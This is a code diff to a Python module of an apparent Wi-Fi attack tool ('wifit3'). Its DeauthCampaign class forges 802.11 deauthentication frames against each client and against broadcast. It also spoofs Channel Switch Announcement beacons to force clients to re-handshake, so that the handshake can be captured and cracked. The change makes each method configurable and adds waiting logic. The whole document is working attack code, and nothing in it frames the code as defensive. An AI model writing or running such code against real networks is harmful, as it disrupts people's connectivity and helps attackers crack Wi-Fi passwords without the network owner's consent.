@@ -2,7 +2,8 @@
 
 Round-robins each associated client with a two-way deauth burst, then a broadcast
 deauth, then a CSA beacon burst each round, until the passive capture records a NEW
-crackable handshake (or the user stops). PMF-required targets ignore deauths: CSA only.
+crackable handshake (or the user stops). ``AutoDeauthSettings`` turns each of the three on
+or off and sets the wait after each. PMF-required targets ignore deauths: CSA only.
 It needs no fake MAC and no association: a channel-only lease for TX, and the sink for
 the stop condition. The always-on
 capture fills ``ap.handshakes``; deauth only kicks clients into re-handshaking.
@@ -11,6 +12,7 @@ from __future__ import annotations
 
 import asyncio
 import logging
+import math
 from dataclasses import dataclass
 from typing import Callable, Optional
 
@@ -23,6 +25,7 @@ from wifit3.dot11.deauth import build_deauth, deauth_nav_bytes
 from wifit3.dot11.mac import BROADCAST_MAC, str_to_mac
 from wifit3.dot11.pmf import PmfPosture
 from wifit3.models import AccessPoint
+from wifit3.persist.config import AutoDeauthSettings
 from wifit3.wlan.array import WlanArray
 from wifit3.wlan.interface import WlanInterface
 
@@ -33,7 +36,6 @@ logger = logging.getLogger(__name__)
 
 BURST_ROUNDS = 10        # deauth_client rounds per client per burst
 BCAST_COUNT = 20         # broadcast-deauth frames at the end of each round
-SETTLE_SEC = 6.0         # wait after a burst for the provoked handshake to land
 CSA_COUNT = 16           # CSA beacons per burst
 CSA_GAP_SEC = 0.104      # ~one beacon interval (100 TU) between CSA beacons
 
@@ -187,8 +189,9 @@ class DeauthCampaign(Campaign):
                 f"[dim]client acks:{self.client_acks}/{self.client_sent} · "
                 f"bcast:{self.bcast_sent} · csa:{self.csa_sent}[/dim]"]
 
-    def __init__(self, array: WlanArray, ap: AccessPoint):
+    def __init__(self, array: WlanArray, ap: AccessPoint, settings: AutoDeauthSettings):
         super().__init__(array, ap)
+        self.settings = settings
         self.client_acks = 0
         self.client_sent = 0
         self.bcast_sent = 0
@@ -212,12 +215,11 @@ class DeauthCampaign(Campaign):
         return [mac for mac, c in self.array.clients.items()
                 if (c.bssid or "").lower() == target and mac not in own]
 
-    def _csa_frame(self) -> Optional[bytes]:
+    def _csa_frame(self, csa_channel: int) -> Optional[bytes]:
         beacon = self.ap.last_beacon_frame
         if not beacon:
             return None
-        channel = self.ap.channel
-        return build_csa_beacon(beacon, csa_target_channel(channel), from_channel=channel)
+        return build_csa_beacon(beacon, csa_channel, from_channel=self.ap.channel)
 
     async def _send_csa_burst(self, iface, frame: bytes) -> None:
         for _ in range(CSA_COUNT):
@@ -228,13 +230,16 @@ class DeauthCampaign(Campaign):
             await asyncio.sleep(CSA_GAP_SEC)
 
     async def _settle(self) -> None:
-        await self.array.wait_until(lambda: self._new_capture() or self.stopped, SETTLE_SEC)
+        await self.array.wait_until(lambda: self._new_capture() or self.stopped, self.settings.delay_sec)
 
     async def _loop(self) -> None:
         self._captures_before_start = self._crackable_captures()
         deauth_allowed = self.ap.pmf_posture in (PmfPosture.DISABLED, PmfPosture.OPTIONAL)
-        csa = self._csa_frame()
-        if not deauth_allowed and csa is None:
+        each_client = self.settings.each_client and deauth_allowed
+        broadcast = self.settings.broadcast and deauth_allowed
+        csa_channel = csa_target_channel(self.ap.channel, self.settings.csa_channel)
+        csa = self._csa_frame(csa_channel) if self.settings.csa else None
+        if not each_client and not broadcast and csa is None:
             self.log(treelog.branch(treelog.on_orange("PMF Required + No beacons seen")
                                     + " [dim](nothing to send)[/dim]"))
             return
@@ -243,17 +248,21 @@ class DeauthCampaign(Campaign):
                 "[italic][orange1]PMF Required:[/orange1] Deauthing with [bold]CSA[/bold] only[/italic]"))
         async with self.array.lease(channel=self.ap.channel, active_monitor=False) as iface:
             while not self.stopped and not self._new_capture():
-                if deauth_allowed:
-                    for mac in self._target_clients():
-                        if self.stopped or self._new_capture():
-                            break
-                        self.log(treelog.branch(f"Deauthing client [bold]{mac}[/bold] [dim](AP→Client)[/dim]"))
-                        res = await deauth_client(iface, self.ap.bssid, mac, rounds=BURST_ROUNDS)
-                        self.client_sent += res.total_sent
-                        self.client_acks += res.total_acked
-                        await self._settle()
+                clients = self._target_clients() if each_client else []
+                for mac in clients:
                     if self.stopped or self._new_capture():
                         break
+                    self.log(treelog.branch(f"Deauthing client [bold]{mac}[/bold] [dim](AP→Client)[/dim]"))
+                    res = await deauth_client(iface, self.ap.bssid, mac, rounds=BURST_ROUNDS)
+                    self.client_sent += res.total_sent
+                    self.client_acks += res.total_acked
+                    await self._settle()
+                if not clients and not broadcast and csa is None:
+                    self.log(treelog.branch("No clients yet [dim](waiting for one)[/dim]"))
+                    await self.array.wait_until(lambda: bool(self._target_clients()) or self.stopped, math.inf)
+                if self.stopped or self._new_capture():
+                    break
+                if broadcast:
                     self.log(treelog.branch("Deauthing [bold]all clients[/bold] [dim](AP→broadcast)[/dim]"))
                     self.bcast_sent += await deauth_broadcast(iface, self.ap.bssid,
                                                               count=BCAST_COUNT)
@@ -261,7 +270,7 @@ class DeauthCampaign(Campaign):
                 if self.stopped or self._new_capture() or csa is None:
                     continue
                 self.log(treelog.branch(
-                    "Spoofing [bold]CSA beacons[/bold] [dim](Channel Switch Announcement)[/dim]"))
+                    f"Spoofing [bold]CSA beacons[/bold] [dim](Channel Switch Announcement to ch {csa_channel})[/dim]"))
                 await self._send_csa_burst(iface, csa)
                 await self._settle()
         self.captured = self._new_capture()
